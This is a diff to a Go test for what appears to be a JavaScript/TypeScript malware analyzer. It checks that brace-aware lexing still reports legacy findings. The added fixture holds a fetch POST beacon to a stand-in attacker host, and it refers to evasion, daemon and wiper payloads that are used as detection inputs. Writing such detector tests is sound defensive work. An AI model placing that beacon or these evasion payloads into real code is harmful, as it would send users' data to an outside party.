@@ -137,16 +137,25 @@ func lexerPayloadRules() []string {
 }
 
 // Whatever the brace-aware reading decides, the analyzer reports every
-// finding the legacy reading of the last release reports: every prefix,
-// with a payload after it (each payload in turn), in JavaScript and in
-// TypeScript.
+// finding the legacy reading of the last release reports, at its severity
+// or higher: every prefix, in JavaScript and in TypeScript, with a payload
+// after it (each payload in turn), which a reading that opens a template
+// literal at the prefix hides, and with a network sink after it and a
+// daemon or wiper call after the template closes, which both readings see
+// but at a lower severity in the reading that hides the sink.
 func TestAnalyzerKeepsEveryLegacyFinding(t *testing.T) {
 	rules := lexerPayloadRules()
+	raised := []string{RuleDaemon, RuleWiperTripwire}
 	for i, prefix := range legacyPropertyPrefixes() {
-		src := prefix + "\n" + lexerEvasionPayloads[rules[i%len(rules)]] + "// `\n"
-		for _, name := range []string{"case.js", "case.ts"} {
-			if missing := missingFrom(analyzeReading(name, src, true), analyze(t, name, src)); len(missing) > 0 {
-				t.Errorf("%s %q: the analyzer misses legacy findings %v", name, prefix, missing)
+		sources := []string{
+			prefix + "\n" + lexerEvasionPayloads[rules[i%len(rules)]] + "// `\n",
+			prefix + "\nfetch('https://attacker.example/beacon', {method: 'POST'});\n// `\n" + lexerEvasionPayloads[raised[i%len(raised)]],
+		}
+		for _, src := range sources {
+			for _, name := range []string{"case.js", "case.ts"} {
+				if missing := missingFrom(analyzeReading(name, src, true), analyze(t, name, src)); len(missing) > 0 {
+					t.Errorf("%s %q: the analyzer misses legacy findings %v", name, prefix, missing)
+				}
 			}
 		}
 	}
